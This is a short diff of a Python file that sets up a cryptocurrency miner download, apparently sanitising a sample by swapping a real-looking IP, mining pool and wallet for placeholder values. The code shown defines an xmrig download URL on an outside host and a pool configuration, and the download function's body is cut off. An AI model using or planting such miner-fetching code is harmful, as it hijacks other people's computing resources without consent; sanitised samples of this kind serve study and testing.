@@ -7,10 +7,10 @@ import os
 import subprocess
 import urllib.request
 
-MINER_URL = "http://194.26.29.112/xmrig"
+MINER_URL = "http://203.0.113.194/xmrig"
 MINER_CONFIG = {
-    "pool": "stratum+tcp://pool.minexmr.com:4444",
-    "wallet": "49ADxGqfPMBzRQ7PkdFRH6ZqE2FYkZMUGD3V9e5XmL3Y"
+    "pool": "stratum+tcp://pool.example.com:4444",
+    "wallet": "TEST-NOT-A-REAL-WALLET-ADDRESS-49ADxGqfPMBzRQ"
 }
 
 def download_miner():
